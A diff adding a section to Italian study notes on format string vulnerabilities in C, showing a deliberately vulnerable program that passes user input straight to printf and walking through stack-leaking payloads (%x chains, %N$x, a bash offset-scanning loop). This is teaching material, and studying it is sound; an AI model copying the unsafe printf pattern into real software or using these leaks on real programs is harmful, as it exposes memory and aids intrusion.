@@ -100,6 +100,79 @@ Anche in questo esempio `snprintf` andrà a leggere i 3 argomenti pushati sullo 
 > - se viene dichiarata come variabile globale: .data
 
 ## Leggere lo stack
+Consideriamo il codice:
+```
+#include <stdio.h>
+
+int main (int argc, char* argv[]) {
+        printf(argv[1]);
+        return 0;
+}
+
+```
+La format string è sullo stack. Possiamo passare a questo codice una forma string che vada a leggere "indietro sullo stack" finché non ritroviamo la format string stessa! (instanziata all'inizio in argv[]) riconoscendola come flag:
+```
+$ ./vuln "AAAA %x %x ... %x"
+buffer: AAAA b7ff0ae0 b7ffddfd ... 41414141
+# senso di lettura: indirizzi bassi --> indirizzi alti
+# 41414141 è AAAA in esadecimale
+```
+Ho messo tanti segnaposto quanti ne bastano per raggiungere la format string salvata sullo stack (che riconosco dal valore esadecimale). Ho di fatto stampato tutto lo stato dello stack. Graficamente:
+```
+INDIRIZZI ALTI
+
+|----------------------| 
+|        %x%x%x%x      | 
+|----------------------| <--------------| qua, cosi che stampi anche 41414141
+|          AAAA        |                |
+|----------------------| <-------|      |
+|          roba        | %x      |      |
+|----------------------|         |      |
+|          ...         |         |      |
+|----------------------|         |      | fino a
+|          roba        | %x      |      |
+|----------------------|         |      |
+|          roba        | %x      |      |  
+|----------------------|         |      | lettura da qua
+| *"AAAA %x %x ... %x" |         |      
+|----------------------|---------|
+
+INDIRIZZI BASSI
+```
+Un metodo piu efficace è usare il segnaposto `%N$x` (**_stampa solo la N variabile nel formato `%x`_**) (è proprio parte del C):
+```
+$ ./vuln "%x %x %x"
+b7ff0590 804849b b7fd5ff4
+
+$ ./vuln "%3\$x" 
+b7fd5ff4
+```
+Infine, con un semplice bash script possiamo migliorare la lettura:
+```
+$ for i in $(seq 1 150); do   echo -e "$i $(./vuln.c.o "AAAB %${i}\$x")"; done
+
+1 AAAB f7fa4e34
+2 AAAB 0
+3 AAAB f7d98cb9
+4 AAAB 2
+...
+146 AAAB 41006f2e
+147 AAAB 20424141
+...
+```
+Nelle righe 146-147, troviamo il flag:
+
+> 146 AAAB **41**006f2e
+>
+> 147 AAAB 20**424141**
+>
+> ricorda che **x86 è little endian** e stai leggendo lo stack **dal basso verso l'alto**.
+
+Possiamo usare questa tecnica per fare information leakage e cercare informazioni rilevanti in memoria.
+
+## Scrivere sullo stack
+
+## Contromisure
 
 
 
